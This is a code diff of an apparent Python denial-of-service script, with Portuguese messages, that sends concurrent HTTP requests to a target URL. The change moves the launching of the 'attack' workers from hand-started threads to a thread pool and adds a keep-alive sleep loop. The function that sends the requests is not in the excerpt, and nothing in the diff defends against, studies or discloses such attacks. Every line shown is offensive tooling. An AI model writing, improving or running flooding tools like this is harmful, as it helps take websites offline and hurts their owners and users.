@@ -1,4 +1,5 @@
 import threading
+from concurrent.futures import ThreadPoolExecutor
 import requests
 import random
 import sys
@@ -67,24 +68,19 @@ def attack():
 
 def start_attack():
     print(f"iniciando ataque em: {target_url}")
-    print(f"lançando {threads_count} threads...")
-    
-    threads = []
-    
-    for i in range(threads_count):
-        t = threading.Thread(target=attack)
-        t.daemon = True # garante que as threads fechem ao encerrar o script principal
-        threads.append(t)
-        t.start()
-        
-    print("ataque em execução. pressione ctrl+c para parar.")
+    print(f"lançando {threads_count} threads via pool...")
     
     try:
-        while True:
-            pass
+        with ThreadPoolExecutor(max_workers=threads_count) as executor:
+            # Lança as tarefas no pool
+            for _ in range(threads_count):
+                executor.submit(attack)
+            
+            print("ataque em execução. pressione ctrl+c para parar.")
+            while True:
+                time.sleep(1)
     except KeyboardInterrupt:
         print("\nataque interrompido pelo usuário.")
         sys.exit()
-
 if __name__ == "__main__":
     start_attack()
